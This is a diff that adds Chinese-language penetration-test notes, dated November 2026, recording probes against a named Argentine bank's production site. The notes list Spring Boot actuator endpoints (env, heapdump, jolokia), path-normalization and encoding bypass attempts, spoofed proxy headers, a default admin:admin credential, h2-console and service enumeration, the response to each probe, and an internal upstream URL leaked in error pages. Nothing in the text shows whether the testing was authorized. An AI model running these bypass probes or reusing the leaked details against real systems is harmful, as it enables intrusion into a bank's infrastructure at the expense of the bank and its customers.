@@ -1,0 +1,13 @@
+实测矩阵（personas.supervielle.com.ar 2026-11-09）：
+- 200: /obi/prestamos/api/actuator/health, /obi/prestamos/api/actuator/health?x=1
+- 401/138B: /actuator,/actuator/,/actuator/env,/actuator/env/,/actuator/info,/actuator/mappings,/actuator/beans,/actuator/configprops,/actuator/threaddump,/actuator/heapdump,/actuator/loggers,/actuator/metrics,/actuator/httptrace,/actuator/refresh,/actuator/gateway/routes,/actuator/jolokia,/actuator/health/,/actuator/health/{component},/actuator/health/liveness,/actuator/health/readiness,/actuator/unknown-x
+- 500/147B（异常包装，detalle 仍为 Full authentication）：/actuator//env、//actuator/env、/actuator/health;/env、/actuator/health;.js/env、/actuator/health%3B/env、/actuator/health/%2e%2e/env
+- 400/435B（Tomcat 拒绝编码斜杠）：/actuator/health%2F..%2Fenv、/actuator/env%2f
+- 401：/actuator/health/../env、/actuator/./env、/actuator/%65nv、/actuator/ENV、/actuator/health/.、/actuator/health%20、/actuator/actuator/../actuator/env
+- TLS reset: /actuator/health/..;/env
+- F5 拦截页 9819B「Solicitud Rechazada」: /actuator/health%00
+- 头伪造全 401：X-Forwarded-For:127.0.0.1、X-Real-IP、X-Forwarded-For:10.0.0.1+X-Forwarded-Proto、X-Original-URL、X-Rewrite-URL、X-Forwarded-Prefix、X-Forwarded-Host:localhost、Authorization: Bearer null、Basic admin:admin；Host: localhost → 404
+- 方法：POST/PUT/DELETE/PATCH → 405，OPTIONS → 200/0B
+- h2-console：/obi/prestamos/api/h2-console → 401；/h2-console → 404；/obi/prestamos/h2-console → 200 但是 SPA 壳
+- 跨服务：usuarios/pagos/transferencias/tarjetas 全 404；cuentas/hub-virtual 全 503；onboarding 200/5752B 为 SPA 回退；inversiones health 200/529B、env/heapdump 401
+附带：任意非 actuator 路径返回 500 并泄露内部上游 https://api.gscorp.ad/supervielle/prod/api-canales/v1.0/canales；公网该域名解析到停放页（208.115.249.234，CN=example.com），不能当内网入口。
